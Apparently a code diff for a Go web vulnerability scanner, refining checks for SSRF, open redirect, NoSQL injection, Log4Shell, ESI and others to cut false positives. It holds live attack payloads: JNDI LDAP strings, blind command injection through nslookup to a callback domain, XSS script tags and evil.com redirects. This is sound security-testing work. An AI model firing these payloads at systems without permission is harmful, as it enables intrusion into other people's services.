 	if err != nil || resp == nil {
 		return nil
@@ -1696,7 +1851,7 @@ func (s *Scanner) checkCRLF(target string, client *http.Client) []Finding {
 			CheckName:   "crlf-injection",
 			Severity:    SeverityMedium,
 			URL:         testURL,
-			Parameter:   "q",
+			Parameter:   param,
 			Payload:     payload,
 			Evidence:    "Injected-Header: true present in response",
 			Description: "CRLF injection: attacker can inject arbitrary HTTP headers",
@@ -2057,26 +2212,24 @@ func (s *Scanner) checkSSRF(target string, client *http.Client) []Finding {
 		"http://[::1]/",
 		"http://0x7f000001/",
 	}
-	params := []string{"url", "uri", "path", "data", "ref", "site"}
-	indicators := []string{"ami-id", "instance-id", "meta-data", "root:", "127.0.0.1"}
+	params := paramsOr(target, "url", "uri", "path", "data", "ref", "site")
+	baseline, _, _ := doGet(client, target)
 
 	for _, param := range params {
 		for _, payload := range ssrfPayloads {
 			testURL := injectParam(target, param, payload)
 			body, resp, err := doGet(client, testURL)
 			if err == nil {
-				for _, ind := range indicators {
-					if strings.Contains(body, ind) {
-						return []Finding{withRaw(resp, body, Finding{
-							CheckName:   "ssrf",
-							Severity:    SeverityHigh,
-							URL:         testURL,
-							Parameter:   param,
-							Payload:     payload,
-							Evidence:    "Internal data indicator found: " + ind,
-							Description: "Server-Side Request Forgery: application fetches attacker-supplied URL revealing internal resources",
-						})}
-					}
+				if ind := ssrfIndicator(body, baseline, payload); ind != "" {
+					return []Finding{withRaw(resp, body, Finding{
+						CheckName:   "ssrf",
+						Severity:    SeverityHigh,
+						URL:         testURL,
+						Parameter:   param,
+						Payload:     payload,
+						Evidence:    "Internal data indicator found: " + ind,
+						Description: "Server-Side Request Forgery: application fetches attacker-supplied URL revealing internal resources",
+					})}
 				}
 			}
 		}
@@ -2086,22 +2239,33 @@ func (s *Scanner) checkSSRF(target string, client *http.Client) []Finding {
 		postBody := injectBodyParam(nil, postParam, payload)
 		body, resp, err := doPost(client, target, "application/x-www-form-urlencoded", postBody)
 		if err == nil {
-			for _, ind := range indicators {
-				if strings.Contains(body, ind) {
-					return []Finding{withRaw(resp, body, Finding{
-						CheckName:   "ssrf",
-						Severity:    SeverityHigh,
-						URL:         target,
-						Parameter:   postParam + " (POST body)",
-						Payload:     payload,
-						Evidence:    "Internal data indicator found: " + ind,
-						Description: "Server-Side Request Forgery via POST: application fetches attacker-supplied URL revealing internal resources",
-					})}
-				}
+			if ind := ssrfIndicator(body, baseline, payload); ind != "" {
+				return []Finding{withRaw(resp, body, Finding{
+					CheckName:   "ssrf",
+					Severity:    SeverityHigh,
+					URL:         target,
+					Parameter:   postParam + " (POST body)",
+					Payload:     payload,
+					Evidence:    "Internal data indicator found: " + ind,
+					Description: "Server-Side Request Forgery via POST: application fetches attacker-supplied URL revealing internal resources",
+				})}
 			}
 		}
 	}
 	return nil
+}
+
+// ssrfIndicator returns the internal-data marker found in body, or "". The
+// payload is removed first and markers already on the unmodified page are
+// ignored, so an application that merely echoes the URL back is not reported.
+func ssrfIndicator(body, baseline, payload string) string {
+	body = strings.ReplaceAll(body, payload, "")
+	for _, ind := range []string{"ami-id", "instance-id", "root:x:0:0", "iam/security-credentials"} {
+		if strings.Contains(body, ind) && !strings.Contains(baseline, ind) {
+			return ind
+		}
+	}
+	return ""
 }
 
 func (s *Scanner) checkXXE(target string, client *http.Client) []Finding {
@@ -2182,6 +2346,21 @@ func (s *Scanner) checkHostHeaderInjection(target string, client *http.Client) [
 	return nil
 }
 
+// dangerousRedirect reports whether a Location header sends the browser to a
+// script URI or to the test's foreign host. A payload merely echoed in the
+// page body is not a redirect.
+func dangerousRedirect(location string) bool {
+	l := strings.ToLower(strings.TrimSpace(location))
+	if strings.HasPrefix(l, "javascript:") || strings.HasPrefix(l, "data:") {
+		return true
+	}
+	// "//evil.com", "/\\evil.com" and "https://evil.com" all leave the site.
+	if i := strings.Index(l, "://"); i >= 0 {
+		l = l[i+3:]
+	}
+	return strings.HasPrefix(strings.TrimLeft(l, "/\\"), "evil.com")
+}
+
 func (s *Scanner) checkOpenRedirectAdvanced(target string, client *http.Client) []Finding {
 	type redirectPayload struct {
 		payload string
@@ -2193,7 +2372,7 @@ func (s *Scanner) checkOpenRedirectAdvanced(target string, client *http.Client) 
 		{"//evil.com/%2f..", "protocol-relative URL with path bypass"},
 		{"/\\evil.com", "backslash redirect bypass"},
 	}
-	params := []string{"url", "redirect", "next", "return", "goto"}
+	params := paramsOr(target, "url", "redirect", "next", "return", "goto")
 
 	for _, param := range params {
 		for _, p := range payloads {
@@ -2203,8 +2382,7 @@ func (s *Scanner) checkOpenRedirectAdvanced(target string, client *http.Client) 
 				continue
 			}
 			location := resp.Header.Get("Location")
-			if strings.Contains(location, "javascript:") || strings.Contains(location, "data:") ||
-				strings.Contains(location, "evil.com") || strings.Contains(body, p.payload) {
+			if dangerousRedirect(location) {
 				return []Finding{withRaw(resp, body, Finding{
 					CheckName:   "redirect-advanced",
 					Severity:    SeverityMedium,
@@ -2221,34 +2399,46 @@ func (s *Scanner) checkOpenRedirectAdvanced(target string, client *http.Client) 
 }
 
 func (s *Scanner) checkHTTPMethodOverride(target string, client *http.Client) []Finding {
-	_, baseResp, err := doGet(client, target)
-	if err != nil || baseResp == nil {
-		return nil
-	}
-	baseStatus := baseResp.StatusCode
-
-	overrideHeaders := []string{"X-HTTP-Method-Override", "X-Method-Override", "X-HTTP-Method"}
-	for _, header := range overrideHeaders {
+	postWith := func(header string) (int, string, *http.Response, error) {
 		req, err := http.NewRequest("POST", target, strings.NewReader(""))
 		if err != nil {
-			continue
+			return 0, "", nil, err
 		}
 		req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
-		req.Header.Set(header, "DELETE")
+		if header != "" {
+			req.Header.Set(header, "DELETE")
+		}
 		resp, err := client.Do(req)
 		if err != nil {
-			continue
+			return 0, "", nil, err
 		}
 		body, _ := io.ReadAll(io.LimitReader(resp.Body, 1<<20))
 		resp.Body.Close()
+		return resp.StatusCode, string(body), resp, nil
+	}
 
-		if resp.StatusCode != baseStatus || strings.Contains(strings.ToLower(string(body)), "deleted") {
-			return []Finding{withRaw(resp, string(body), Finding{
+	// Compare against the same POST without an override header: only a
+	// difference the header causes is evidence. An error status (405, 501)
+	// means the override was refused, not honoured.
+	plainStatus, plainBody, _, err := postWith("")
+	if err != nil {
+		return nil
+	}
+	plainDeleted := strings.Contains(strings.ToLower(plainBody), "deleted")
+
+	for _, header := range []string{"X-HTTP-Method-Override", "X-Method-Override", "X-HTTP-Method"} {
+		status, body, resp, err := postWith(header)
+		if err != nil || status >= 400 {
+			continue
+		}
+		deleted := strings.Contains(strings.ToLower(body), "deleted") && !plainDeleted
+		if status != plainStatus || deleted {
+			return []Finding{withRaw(resp, body, Finding{
 				CheckName:   "http-method-override",
 				Severity:    SeverityMedium,
 				URL:         target,
 				Payload:     header + ": DELETE",
-				Evidence:    fmt.Sprintf("Response status %d with override (baseline GET: %d)", resp.StatusCode, baseStatus),
+				Evidence:    fmt.Sprintf("Response status %d with override (same POST without it: %d)", status, plainStatus),
 				Description: "HTTP method override accepted: server processes method override headers enabling potential access control bypass",
 			})}
 		}
@@ -2494,7 +2684,7 @@ func extractJWTs(s string) []string {
 }
 
 func (s *Scanner) checkIDOR(target string, client *http.Client) []Finding {
-	params := []string{"id", "user_id", "account", "uid", "profile"}
+	params := paramsOr(target, "id", "user_id", "account", "uid", "profile")
 
 	for _, param := range params {
 		url1 := injectParam(target, param, "1")
@@ -2631,7 +2821,7 @@ func (s *Scanner) checkSecurityHeaders(target string, client *http.Client) []Fin
 // --- OOB Blind Checks ---
 
 func (s *Scanner) checkBlindSSRF(target string, client *http.Client) []Finding {
-	params := []string{"url", "redirect", "callback"}
+	params := paramsOr(target, "url", "redirect", "callback")
 	for _, param := range params {
 		oobURL := s.oobInject("http", Finding{
 			CheckName:   "blind-ssrf",
@@ -2662,7 +2852,7 @@ func (s *Scanner) checkBlindXSS(target string, client *http.Client) []Finding {
 		fmt.Sprintf(`<script src="%s"></script>`, oobURL),
 		fmt.Sprintf(`<img src="%s">`, oobURL),
 	}
-	params := []string{"name", "comment", "feedback"}
+	params := paramsOr(target, "name", "comment", "feedback")
 	for _, param := range params {
 		for _, payload := range xssPayloads {
 			postBody := injectBodyParam(nil, param, payload)
@@ -2689,6 +2879,12 @@ func (s *Scanner) checkBlindXXE(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkBlindCmdI(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"cmd"}, func(param string) []Finding {
+		return s.checkBlindCmdIParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkBlindCmdIParam(target string, client *http.Client, param string) []Finding {
 	oobDomain := s.oobInject("dns", Finding{
 		CheckName:   "blind-cmdi",
 		Severity:    SeverityCritical,
@@ -2704,7 +2900,7 @@ func (s *Scanner) checkBlindCmdI(target string, client *http.Client) []Finding {
 		fmt.Sprintf("`nslookup %s`", oobDomain),
 	}
 	for _, payload := range payloads {
-		testURL := injectParam(target, "cmd", payload)
+		testURL := injectParam(target, param, payload)
 		doGet(client, testURL)
 	}
 	return nil
@@ -2767,7 +2963,7 @@ func (s *Scanner) checkELInjection(target string, client *http.Client) []Finding
 		"${T(java.lang.Thread).sleep(5000)}",
 		"#{T(java.lang.Thread).sleep(5000)}",
 	}
-	params := []string{"q", "search", "input"}
+	params := paramsOr(target, "q", "search", "input")
 
 	for _, param := range params {
 		for _, payload := range payloads {
@@ -2803,7 +2999,7 @@ func (s *Scanner) checkELInjection(target string, client *http.Client) []Finding
 
 func (s *Scanner) checkPerlOpen(target string, client *http.Client) []Finding {
 	payload := "|sleep 5"
-	params := []string{"file", "path"}
+	params := paramsOr(target, "file", "path")
 
 	baseStart := time.Now()
 	doGet(client, target)
@@ -2852,7 +3048,7 @@ func (s *Scanner) checkPerlOpen(target string, client *http.Client) []Finding {
 
 func (s *Scanner) checkRubyOpen(target string, client *http.Client) []Finding {
 	payload := "| sleep 5"
-	params := []string{"file", "path"}
+	params := paramsOr(target, "file", "path")
 
 	baseStart := time.Now()
 	doGet(client, target)
@@ -2887,35 +3083,30 @@ func (s *Scanner) checkRubyOpen(target string, client *http.Client) []Finding {
 // --- Additional Vulnerability Checks ---
 
 func (s *Scanner) checkESIInjection(target string, client *http.Client) []Finding {
-	payload := `<esi:include src="http://evil.com"/>`
-	params := []string{"q", "search", "input", "content"}
+	// An edge server that processes ESI removes the comment tag, joining the
+	// two markers; an application that only echoes input keeps the tag.
+	payload := `pry<esi:comment text="x"/>esi`
+	const processed = "pryesi"
+	baseline, _, _ := doGet(client, target)
+	if strings.Contains(baseline, processed) {
+		return nil
+	}
+	params := paramsOr(target, "q", "search", "input", "content")
 	for _, param := range params {
 		testURL := injectParam(target, param, payload)
 		body, resp, err := doGet(client, testURL)
 		if err != nil {
 			continue
 		}
-		if strings.Contains(body, payload) || strings.Contains(body, "<esi:") {
+		if strings.Contains(body, processed) {
 			return []Finding{withRaw(resp, body, Finding{
 				CheckName:   "esi-injection",
 				Severity:    SeverityHigh,
 				URL:         testURL,
 				Parameter:   param,
 				Payload:     payload,
-				Evidence:    "ESI tag reflected or processed in response",
+				Evidence:    "ESI comment tag was removed from the reflected value",
 				Description: "Edge Side Include injection: ESI tags processed by edge server enabling SSRF and XSS",
-			})}
-		}
-		lower := strings.ToLower(body)
-		if strings.Contains(lower, "esi") && (strings.Contains(lower, "error") || strings.Contains(lower, "invalid")) {
-			return []Finding{withRaw(resp, body, Finding{
-				CheckName:   "esi-injection",
-				Severity:    SeverityMedium,
-				URL:         testURL,
-				Parameter:   param,
-				Payload:     payload,
-				Evidence:    "ESI-related error in response",
-				Description: "Potential ESI injection: server recognizes ESI tags indicating edge processing capability",
 			})}
 		}
 	}
@@ -2923,18 +3114,20 @@ func (s *Scanner) checkESIInjection(target string, client *http.Client) []Findin
 }
 
 func (s *Scanner) checkNoSQLi(target string, client *http.Client) []Finding {
+	// Each payload has a control that looks the same but is not an operator.
+	// Only a difference between the two is evidence; an application that just
+	// echoes or rejects both answers them alike.
 	type nosqlPayload struct {
-		value string
-		desc  string
+		value   string
+		control string
+		desc    string
 	}
 	payloads := []nosqlPayload{
-		{`{"$gt":""}`, "MongoDB $gt operator"},
-		{`[$ne]=1`, "MongoDB $ne array injection"},
-		{`|| '1'=='1`, "JavaScript expression injection"},
+		{`{"$gt":""}`, `{"xgt":""}`, "MongoDB $gt operator"},
+		{`[$ne]=1`, `[xne]=1`, "MongoDB $ne array injection"},
+		{`|| '1'=='1`, `|| '1'=='2`, "JavaScript expression injection"},
 	}
-	params := []string{"id", "username", "q", "search"}
-
-	baseBody, _, _ := doGet(client, target)
+	params := paramsOr(target, "id", "username", "q", "search")
 
 	for _, param := range params {
 		for _, p := range payloads {
@@ -2943,24 +3136,41 @@ func (s *Scanner) checkNoSQLi(target string, client *http.Client) []Finding {
 			if err != nil {
 				continue
 			}
-			if body != baseBody && len(body) > 10 {
-				lower := strings.ToLower(body)
-				if strings.Contains(lower, "mongo") || strings.Contains(lower, "bson") ||
-					len(body)-len(baseBody) > 100 || len(body)-len(baseBody) < -100 {
-					return []Finding{withRaw(resp, body, Finding{
-						CheckName:   "nosql-injection",
-						Severity:    SeverityHigh,
-						URL:         testURL,
-						Parameter:   param,
-						Payload:     p.value,
-						Evidence:    fmt.Sprintf("Response differs: %s (%d vs %d bytes)", p.desc, len(body), len(baseBody)),
-						Description: "NoSQL injection: application query manipulated via NoSQL operator injection",
-					})}
-				}
+			controlBody, _, err := doGet(client, injectParam(target, param, p.control))
+			if err != nil {
+				continue
+			}
+			lower, controlLower := strings.ToLower(body), strings.ToLower(controlBody)
+			mongoError := (strings.Contains(lower, "mongo") || strings.Contains(lower, "bson")) &&
+				!strings.Contains(controlLower, "mongo") && !strings.Contains(controlLower, "bson")
+			diff := len(body) - len(controlBody)
+			if mongoError || diff > 100 || diff < -100 {
+				return []Finding{withRaw(resp, body, Finding{
+					CheckName:   "nosql-injection",
+					Severity:    SeverityHigh,
+					URL:         testURL,
+					Parameter:   param,
+					Payload:     p.value,
+					Evidence:    fmt.Sprintf("Response differs: %s (%d bytes vs %d for the control %s)", p.desc, len(body), len(controlBody), p.control),
+					Description: "NoSQL injection: application query manipulated via NoSQL operator injection",
+				})}
 			}
 		}
 	}
 	return nil
+}
+
+// log4jIndicator reports a Log4j error marker in body that is neither the
+// echoed payload nor already present on the unmodified page.
+func log4jIndicator(body, baseline, payload string) bool {
+	lower := strings.ToLower(strings.ReplaceAll(body, payload, ""))
+	base := strings.ToLower(baseline)
+	for _, ind := range []string{"jndi", "log4j", "classnotfound", "javax.naming"} {
+		if strings.Contains(lower, ind) && !strings.Contains(base, ind) {
+			return true
+		}
+	}
+	return false
 }
 
 func (s *Scanner) checkLog4Shell(target string, client *http.Client) []Finding {
@@ -2975,6 +3185,7 @@ func (s *Scanner) checkLog4Shell(target string, client *http.Client) []Finding {
 		jndiPayload = fmt.Sprintf("${jndi:ldap://%s/test}", oobDomain)
 	}
 
+	baseline, _, _ := doGet(client, target)
 	headerNames := []string{"User-Agent", "X-Forwarded-For", "Referer", "X-Api-Version"}
 	for _, header := range headerNames {
 		req, err := http.NewRequest("GET", target, nil)
@@ -2989,9 +3200,7 @@ func (s *Scanner) checkLog4Shell(target string, client *http.Client) []Finding {
 		bodyBytes, _ := io.ReadAll(io.LimitReader(resp.Body, 1<<20))
 		resp.Body.Close()
 		body := string(bodyBytes)
-		lower := strings.ToLower(body)
-		if strings.Contains(lower, "jndi") || strings.Contains(lower, "lookup") ||
-			strings.Contains(lower, "log4j") || strings.Contains(lower, "classnotfound") {
+		if log4jIndicator(body, baseline, jndiPayload) {
 			return []Finding{withRaw(resp, body, Finding{
 				CheckName:   "log4shell",
 				Severity:    SeverityCritical,
@@ -3003,15 +3212,14 @@ func (s *Scanner) checkLog4Shell(target string, client *http.Client) []Finding {
 		}
 	}
 
-	params := []string{"q", "search", "username"}
+	params := paramsOr(target, "q", "search", "username")
 	for _, param := range params {
 		testURL := injectParam(target, param, jndiPayload)
 		body, resp, err := doGet(client, testURL)
 		if err != nil {
 			continue
 		}
-		lower := strings.ToLower(body)
-		if strings.Contains(lower, "jndi") || strings.Contains(lower, "lookup") || strings.Contains(lower, "log4j") {
+		if log4jIndicator(body, baseline, jndiPayload) {
 			return []Finding{withRaw(resp, body, Finding{
 				CheckName:   "log4shell",
 				Severity:    SeverityCritical,
@@ -3027,8 +3235,7 @@ func (s *Scanner) checkLog4Shell(target string, client *http.Client) []Finding {
 	postBody := injectBodyParam(nil, "username", jndiPayload)
 	body, resp, err := doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil {
-		lower := strings.ToLower(body)
-		if strings.Contains(lower, "jndi") || strings.Contains(lower, "lookup") || strings.Contains(lower, "log4j") {
+		if log4jIndicator(body, baseline, jndiPayload) {
 			return []Finding{withRaw(resp, body, Finding{
 				CheckName:   "log4shell",
 				Severity:    SeverityCritical,
@@ -3144,7 +3351,7 @@ func (s *Scanner) checkFileUpload(target string, client *http.Client) []Finding 
 
 func (s *Scanner) checkStoredXSSProbe(target string, client *http.Client) []Finding {
 	canary := fmt.Sprintf("<pry-xss-%d>", time.Now().UnixNano()%100000)
-	params := []string{"name", "comment", "title", "message", "body", "content", "description", "feedback"}
+	params := paramsOr(target, "name", "comment", "title", "message", "body", "content", "description", "feedback")
 
 	for _, param := range params {
 		postBody := injectBodyParam(nil, param, canary)
@@ -3180,7 +3387,7 @@ func (s *Scanner) checkSuspectTransform(target string, client *http.Client) []Fi
 		{`\u0041`, "A", "unicode escape processing"},
 		{"zx%23%3Cq%3Ezy", "zx#<q>zy", "URL decode and reflect"},
 	}
-	params := []string{"q", "search", "input", "name"}
+	params := paramsOr(target, "q", "search", "input", "name")
 
 	for _, param := range params {
 		for _, probe := range probes {
@@ -3206,7 +3413,7 @@ func (s *Scanner) checkSuspectTransform(target string, client *http.Client) []Fi
 }
 
 func (s *Scanner) checkIISTilde(target string, client *http.Client) []Finding {
-	_, baseResp, err := doGet(client, target+"/pry-nonexistent-baseline-404")
+	_, baseResp, err := doGet(client, targetBase(target)+"/pry-nonexistent-baseline-404")
 	if err != nil {
 		return nil
 	}
@@ -3214,7 +3421,7 @@ func (s *Scanner) checkIISTilde(target string, client *http.Client) []Finding {
 
 	tildePatterns := []string{"/~1", "/a~1", "/a~1.aspx", "/*~1*/.aspx"}
 	for _, pattern := range tildePatterns {
-		_, resp, err := doGet(client, target+pattern)
+		_, resp, err := doGet(client, targetBase(target)+pattern)
 		if err != nil {
 			continue
 		}
@@ -3222,7 +3429,7 @@ func (s *Scanner) checkIISTilde(target string, client *http.Client) []Finding {
 			return []Finding{withRaw(resp, "", Finding{
 				CheckName:   "iis-tilde",
 				Severity:    SeverityMedium,
-				URL:         target + pattern,
+				URL:         targetBase(target) + pattern,
 				Payload:     pattern,
 				Evidence:    fmt.Sprintf("Tilde pattern returned status %d (baseline=%d)", resp.StatusCode, baseStatus),
 				Description: "IIS short name enumeration: server responds differently to tilde (~) patterns, indicating Windows 8.3 short filename disclosure",
@@ -3232,13 +3439,27 @@ func (s *Scanner) checkIISTilde(target string, client *http.Client) []Finding {
 	return nil
 }
 
+// similarLength reports whether two body lengths are within 10% of each other.
+func similarLength(a, b int) bool {
+	d := a - b
+	if d < 0 {
+		d = -d
+	}
+	max := a
+	if b > max {
+		max = b
+	}
+	return d <= max/10
+}
+
 func (s *Scanner) checkBackslashPowered(target string, client *http.Client) []Finding {
-	baseBody, baseResp, err := doGet(client, target+"/")
+	baseBody, baseResp, err := doGet(client, targetBase(target)+"/")
 	if err != nil {
 		return nil
 	}
 	baseStatus := baseResp.StatusCode
 	baseLen := len(baseBody)
+	notFoundBody, notFoundResp, _ := doGet(client, targetBase(target)+"/pry-nonexistent-baseline-404")
 
 	type bsProbe struct {
 		path string
@@ -3252,7 +3473,7 @@ func (s *Scanner) checkBackslashPowered(target string, client *http.Client) []Fi
 	}
 
 	for _, probe := range probes {
-		body, resp, err := doGet(client, target+probe.path)
+		body, resp, err := doGet(client, targetBase(target)+probe.path)
 		if err != nil {
 			continue
 		}
@@ -3260,11 +3481,19 @@ func (s *Scanner) checkBackslashPowered(target string, client *http.Client) []Fi
 		if lenDiff < 0 {
 			lenDiff = -lenDiff
 		}
+		// An error page (404, 400, ...) for an odd path is the normal answer.
+		// So is a catch-all page that also serves any made-up path.
+		if resp.StatusCode >= 400 {
+			continue
+		}
+		if notFoundResp != nil && resp.StatusCode == notFoundResp.StatusCode && similarLength(len(body), len(notFoundBody)) {
+			continue
+		}
 		if resp.StatusCode != baseStatus || (baseLen > 0 && lenDiff > baseLen/2 && len(body) > 50) {
 			return []Finding{withRaw(resp, body, Finding{
 				CheckName:   "backslash-powered",
 				Severity:    SeverityMedium,
-				URL:         target + probe.path,
+				URL:         targetBase(target) + probe.path,
 				Payload:     probe.path,
 				Evidence:    fmt.Sprintf("Path normalization via %s: status=%d (baseline=%d), len=%d (baseline=%d)", probe.desc, resp.StatusCode, baseStatus, len(body), baseLen),
 				Description: "Backslash-powered path normalization: server processes backslash differently, indicating potential path traversal or access control bypass",
@@ -3282,7 +3511,7 @@ func (s *Scanner) checkWebCacheDeception(target string, client *http.Client) []F
 
 	extensions := []string{".css", ".js", ".png", ".jpg", ".gif", ".ico"}
 	for _, ext := range extensions {
-		testURL := strings.TrimRight(target, "/") + "/nonexistent" + ext
+		testURL := targetBase(target) + "/nonexistent" + ext
 		body, resp, err := doGet(client, testURL)
 		if err != nil {
 			continue
@@ -3323,7 +3552,7 @@ func (s *Scanner) checkPHPObjectInjection(target string, client *http.Client) []
 		"is not a valid serialized",
 	}
 
-	params := []string{"data", "obj", "input", "payload", "token", "session"}
+	params := paramsOr(target, "data", "obj", "input", "payload", "token", "session")
 	for _, param := range params {
 		for _, payload := range phpPayloads {
 			testURL := injectParam(target, param, payload)
@@ -3348,7 +3577,11 @@ func (s *Scanner) checkPHPObjectInjection(target string, client *http.Client) []
 		}
 	}
 
-	for _, param := range params[:3] {
+	postParams := params
+	if len(postParams) > 3 {
+		postParams = postParams[:3]
+	}
+	for _, param := range postParams {
 		postBody := injectBodyParam(nil, param, phpPayloads[0])
 		body, resp, err := doPost(client, target, "application/x-www-form-urlencoded", postBody)
 		if err != nil {
@@ -3572,7 +3805,7 @@ func (s *Scanner) checkSQLiTamper(target string, client *http.Client) []Finding 
 		"odbc sql server driver",
 	}
 
-	params := []string{"id", "q", "search", "username"}
+	params := paramsOr(target, "id", "q", "search", "username")
 	for _, param := range params {
 		for _, payload := range payloads {
 			testURL := injectParam(target, param, payload.value)
@@ -3600,7 +3833,7 @@ func (s *Scanner) checkSQLiTamper(target string, client *http.Client) []Finding 
 }
 
 func (s *Scanner) checkTypeConfusion(target string, client *http.Client) []Finding {
-	params := []string{"id", "admin", "role", "active", "verified"}
+	params := paramsOr(target, "id", "admin", "role", "active", "verified")
 
 	for _, param := range params {
 		baseURL := injectParam(target, param, "1")
